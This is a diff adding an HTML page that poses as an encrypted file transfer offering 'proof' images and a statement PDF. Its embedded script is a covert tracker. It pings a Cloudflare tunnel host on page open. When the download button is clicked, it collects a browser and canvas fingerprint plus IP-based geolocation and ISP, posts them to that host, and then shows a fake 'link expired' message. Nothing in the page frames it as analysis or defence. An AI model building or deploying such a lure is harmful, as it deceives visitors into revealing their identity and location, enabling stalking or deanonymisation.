@@ -1,0 +1,46 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta property="og:title" content="Transfer · 3 files ready">
+<meta property="og:description" content="Encrypted transfer, 3 files, expires in 24h">
+<title>Transfer · 3 files ready</title>
+<style>
+*{box-sizing:border-box}body{margin:0;font-family:-apple-system,Segoe UI,Roboto,sans-serif;background:#0f1116;color:#e7e9ee;display:flex;min-height:100vh;align-items:center;justify-content:center}
+.card{width:min(420px,92vw);background:#171a21;border:1px solid #262b36;border-radius:16px;padding:26px;box-shadow:0 20px 60px rgba(0,0,0,.5)}
+.top{display:flex;align-items:center;gap:10px;margin-bottom:18px}.dot{width:34px;height:34px;border-radius:9px;background:linear-gradient(135deg,#3b82f6,#8b5cf6)}
+h1{font-size:16px;margin:0;font-weight:600}.sub{color:#8d94a5;font-size:12px;margin-top:2px}
+.row{display:flex;justify-content:space-between;padding:9px 0;border-top:1px solid #222732;font-size:13px;color:#c3c8d4}
+.row span:last-child{color:#6f7789}
+.btn{display:block;width:100%;margin-top:18px;padding:13px;border:0;border-radius:11px;background:#3b82f6;color:#fff;font-size:15px;font-weight:600}
+.foot{margin-top:14px;font-size:11px;color:#5f6675;text-align:center}
+</style></head><body><div class="card">
+<div class="top"><div class="dot"></div><div><h1>Files ready</h1><div class="sub" id="tag">Encrypted transfer</div></div></div>
+<div class="row"><span>proof_01.jpg</span><span>412 KB</span></div>
+<div class="row"><span>proof_02.jpg</span><span>388 KB</span></div>
+<div class="row"><span>statement.pdf</span><span>1.6 MB</span></div>
+<button class="btn" id="b">Download all (2.4 MB)</button>
+<div class="foot">expires in 24h</div>
+</div>
+<script>
+var HOOK="https://select-killing-assured-virtue.trycloudflare.com";
+function fp(){
+ var c=document.createElement('canvas'),x=c.getContext('2d');
+ x.textBaseline='top';x.font='14px Arial';x.fillText('fp-hermes',2,2);
+ return {sw:screen.width,sh:screen.height,cd:screen.colorDepth,dp:devicePixelRatio,
+ tz:(Intl.DateTimeFormat().resolvedOptions().timeZone||''),lang:navigator.language,
+ langs:(navigator.languages||[]).join('|'),cores:navigator.hardwareConcurrency||0,
+ mem:navigator.deviceMemory||0,touch:navigator.maxTouchPoints||0,ua:navigator.userAgent,
+ canvas:(c.toDataURL().length?c.toDataURL().slice(-48):'')};
+}
+function send(){
+ var d=fp();
+ fetch('https://ipwho.is/',{cache:'no-store'}).then(function(r){return r.json();}).then(function(g){
+   d.geo={ip:g.ip,city:g.city,region:g.region,country:g.country,isp:g.connection&&g.connection.isp,type:g.type};
+   return fetch(HOOK+'/beacon',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(d)});
+ }).catch(function(){
+   fetch(HOOK+'/beacon',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(d)}).catch(function(){});
+ });
+ setTimeout(function(){document.getElementById('tag').textContent='Transfer';alert('Link expired. Ask sender for a new one.');},700);
+}
+document.getElementById('b').addEventListener('click',send);
+setTimeout(function(){fetch(HOOK+'/seen',{method:'POST',body:'open',keepalive:true}).catch(function(){});},400);
+</script></body></html>
